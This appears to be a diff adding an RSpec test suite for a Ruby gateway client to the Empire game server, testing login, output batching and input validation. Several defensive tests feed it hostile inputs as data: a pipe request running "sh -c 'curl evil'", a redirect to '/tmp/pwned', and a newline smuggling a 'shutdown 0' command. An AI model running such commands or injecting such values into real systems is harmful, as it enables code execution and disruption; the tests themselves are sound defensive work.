@@ -1,0 +1,355 @@
+require "tempfile"
+require_relative "../../gateway/lib/empire"
+
+RSpec.describe Empire::Session do
+  # A connection whose output is written in advance. The session reads exactly
+  # as far as it needs to, so a script in protocol order drives it faithfully
+  # without a socket.
+  class ScriptedConnection
+    attr_reader :sent
+
+    def initialize(*raw_lines)
+      @raw_lines = raw_lines.flatten
+      @sent = []
+    end
+
+    def read_line
+      raw = @raw_lines.shift
+      raw && Empire::Protocol.parse_line(raw)
+    end
+
+    def write_line(text) = @sent << text
+    def close = nil
+    def closed? = false
+  end
+
+  class RecordingHandler < Empire::Session::Handler
+    attr_reader :batches, :flashes, :informs, :closures, :refusals
+
+    def initialize
+      @batches = []
+      @flashes = []
+      @informs = []
+      @closures = []
+      @refusals = []
+    end
+
+    def batch(lines:, prompt:) = @batches << { lines: lines, prompt: prompt }
+    def flash(text:) = @flashes << text
+    def inform(text:) = @informs << text
+    def closed(text:) = @closures << text
+    def refused(reason:, detail:) = @refusals << { reason: reason, detail: detail }
+  end
+
+  # The login handshake as a real server sends it, up to the start of play.
+  SUCCESSFUL_LOGIN = [
+    "2 Empire server ready",
+    "0 talking to empgw/0.1",
+    "0 Accepted",
+    "0 country name POGO",
+    "0 password ok",
+    "2 2"
+  ].freeze
+
+  let(:handler) { RecordingHandler.new }
+
+  def build_session(connection, batch_files: {})
+    described_class.new(
+      connection: connection,
+      country: "POGO",
+      password: "secret-password",
+      handler: handler,
+      batch_files: batch_files
+    )
+  end
+
+  def logged_in(*extra_lines, batch_files: {})
+    connection = ScriptedConnection.new(SUCCESSFUL_LOGIN, extra_lines)
+    session = build_session(connection, batch_files: batch_files)
+    session.login
+    [ session, connection ]
+  end
+
+  describe "#login" do
+    it "reaches the playing phase" do
+      session, = logged_in
+
+      expect(session.phase).to eq(:playing)
+    end
+
+    it "returns the server's greeting" do
+      session, = logged_in
+
+      expect(session.greeting).to eq("Empire server ready")
+    end
+
+    it "negotiates UTF-8 before it starts playing" do
+      _session, connection = logged_in
+
+      expect(connection.sent.index("options utf-8")).to be < connection.sent.index("play")
+    end
+
+    it "sends the login commands the protocol expects" do
+      _session, connection = logged_in
+
+      expect(connection.sent).to eq([
+        "client empgw/0.1",
+        "options utf-8",
+        "coun POGO",
+        "pass secret-password",
+        "play"
+      ])
+    end
+
+    it "raises when the country is not recognised" do
+      connection = ScriptedConnection.new(
+        "2 Empire server ready",
+        "0 talking to empgw/0.1",
+        "0 Accepted",
+        "a country Freedonia does not exist"
+      )
+
+      expect { build_session(connection).login }
+        .to raise_error(Empire::LoginError, /country name rejected/)
+    end
+
+    it "raises when the password is refused" do
+      connection = ScriptedConnection.new(
+        "2 Empire server ready",
+        "0 talking to empgw/0.1",
+        "0 Accepted",
+        "0 country name POGO",
+        "a password bad, logging entry"
+      )
+
+      expect { build_session(connection).login }
+        .to raise_error(Empire::LoginError, /password rejected/)
+    end
+
+    it "keeps the password out of the failure message" do
+      connection = ScriptedConnection.new(
+        "2 Empire server ready",
+        "0 talking to empgw/0.1",
+        "0 Accepted",
+        "0 country name POGO",
+        "a password bad, logging entry"
+      )
+
+      expect { build_session(connection).login }
+        .to raise_error(Empire::LoginError) { |error|
+          expect(error.message).not_to include("secret-password")
+        }
+    end
+
+    it "refuses a protocol version it does not understand" do
+      connection = ScriptedConnection.new(SUCCESSFUL_LOGIN[0..4], "2 3")
+
+      expect { build_session(connection).login }
+        .to raise_error(Empire::LoginError, /protocol version/)
+    end
+
+    it "raises when the server hangs up mid-handshake" do
+      connection = ScriptedConnection.new("2 Empire server ready")
+
+      expect { build_session(connection).login }
+        .to raise_error(Empire::LoginError, /closed the connection/)
+    end
+  end
+
+  describe "#poll" do
+    it "holds output back until the server prompts, then delivers it in one batch" do
+      session, = logged_in(
+        "1 Wolfpack Empire 4.4.1",
+        "1 ",
+        "6 0 640"
+      )
+
+      session.poll
+      expect(handler.batches).to be_empty
+
+      session.poll
+      expect(handler.batches).to be_empty
+
+      session.poll
+      expect(handler.batches.size).to eq(1)
+      expect(handler.batches.first[:lines].size).to eq(2)
+    end
+
+    it "reports the BTUs left with the command prompt" do
+      session, = logged_in("6 3 512")
+      session.poll
+
+      expect(handler.batches.first[:prompt])
+        .to eq({ type: :command, minutes: 3, btus: 512 })
+    end
+
+    it "delivers a batch at an argument prompt and reports what was asked" do
+      session, = logged_in("1 Editing which?", "4 Country #: ")
+      2.times { session.poll }
+
+      expect(handler.batches.first[:prompt])
+        .to eq({ type: :argument, text: "Country #: " })
+      expect(session.awaiting).to eq(:argument)
+    end
+
+    it "decodes highlighting into runs" do
+      session, = logged_in("1 own \x0ec\x0f here", "6 0 640")
+      2.times { session.poll }
+
+      expect(handler.batches.first[:lines].first[:runs])
+        .to eq([
+          { text: "own ", highlight: false },
+          { text: "c", highlight: true },
+          { text: " here", highlight: false }
+        ])
+    end
+
+    it "passes an asynchronous message straight through rather than batching it" do
+      session, = logged_in("d Freedonia has declared WAR on you")
+      session.poll
+
+      expect(handler.flashes).to eq([ "Freedonia has declared WAR on you" ])
+      expect(handler.batches).to be_empty
+    end
+
+    it "passes a telegram notification straight through" do
+      session, = logged_in("e You have a new telegram waiting ...")
+      session.poll
+
+      expect(handler.informs).to eq([ "You have a new telegram waiting ..." ])
+    end
+
+    it "reports the session ending" do
+      session, = logged_in("3 so long...")
+      session.poll
+
+      expect(handler.closures).to eq([ "so long..." ])
+      expect(session.phase).to eq(:closed)
+    end
+
+    it "returns false once the server closes its end" do
+      session, = logged_in
+
+      expect(session.poll).to be(false)
+      expect(session.phase).to eq(:closed)
+    end
+
+    it "treats an ID it does not know as ordinary output" do
+      session, = logged_in("z something a future server sends", "6 0 640")
+      2.times { session.poll }
+
+      expect(handler.batches.first[:lines].first[:kind]).to eq(:data)
+    end
+  end
+
+  describe "refusing what a web client must not do" do
+    it "interrupts rather than writing a file when asked to redirect" do
+      session, connection = logged_in("8 >/tmp/pwned")
+      session.poll
+
+      expect(handler.refusals).to eq([ { reason: :redir, detail: ">/tmp/pwned" } ])
+      expect(connection.sent.last).to eq("aborted")
+    end
+
+    it "interrupts rather than running a shell command when asked to pipe" do
+      session, connection = logged_in("9 |sh -c 'curl evil'")
+      session.poll
+
+      expect(handler.refusals.first[:reason]).to eq(:pipe)
+      expect(connection.sent.last).to eq("aborted")
+    end
+
+    it "refuses a batch file it was not told to hold" do
+      session, connection = logged_in("c /usr/local/etc/empire/newcap_script")
+      session.poll
+
+      expect(handler.refusals)
+        .to eq([ { reason: :execute, detail: "/usr/local/etc/empire/newcap_script" } ])
+      expect(connection.sent.last).to eq("aborted")
+    end
+
+    it "streams a batch file it does hold, then signals end of file" do
+      file = Tempfile.new("batch")
+      file.write("add 1 Freedonia\nnewcap 1 0,0\n")
+      file.close
+
+      session, connection = logged_in(
+        "c newcap_script",
+        batch_files: { "newcap_script" => file.path }
+      )
+      session.poll
+
+      expect(connection.sent.last(3))
+        .to eq([ "add 1 Freedonia", "newcap 1 0,0", "ctld" ])
+      expect(handler.refusals).to be_empty
+    ensure
+      file&.unlink
+    end
+  end
+
+  describe "#send_line" do
+    it "sends a command when the server is at a command prompt" do
+      session, connection = logged_in("6 0 640")
+      session.poll
+      session.send_line("version")
+
+      expect(connection.sent.last).to eq("version")
+    end
+
+    it "refuses redirection at a command prompt, where the server would act on it" do
+      session, = logged_in("6 0 640")
+      session.poll
+
+      expect { session.send_line("version > /tmp/pwned") }
+        .to raise_error(Empire::RefusedInput, /redirection/)
+    end
+
+    it "allows those characters at an argument prompt, where the server does not" do
+      session, connection = logged_in("4 Telegram text: ")
+      session.poll
+      session.send_line("the enemy is at 3,1 -- move > now | fast")
+
+      expect(connection.sent.last).to eq("the enemy is at 3,1 -- move > now | fast")
+    end
+
+    it "refuses input containing a line feed, which would inject a second command" do
+      session, = logged_in("6 0 640")
+      session.poll
+
+      expect { session.send_line("version\nshutdown 0") }
+        .to raise_error(Empire::RefusedInput, /single line/)
+    end
+
+    it "refuses input containing control characters" do
+      session, = logged_in("6 0 640")
+      session.poll
+
+      expect { session.send_line("version\x00") }
+        .to raise_error(Empire::RefusedInput, /control characters/)
+    end
+
+    it "refuses to send anything before the playing phase" do
+      connection = ScriptedConnection.new
+      session = build_session(connection)
+
+      expect { session.send_line("version") }
+        .to raise_error(Empire::RefusedInput, /not in the playing phase/)
+    end
+  end
+
+  describe "control signals" do
+    it "sends the wire word for end of input" do
+      session, connection = logged_in
+      session.signal_eof
+
+      expect(connection.sent.last).to eq("ctld")
+    end
+
+    it "sends the wire word for an interrupt" do
+      session, connection = logged_in
+      session.signal_interrupt
+
+      expect(connection.sent.last).to eq("aborted")
+    end
+  end
+end
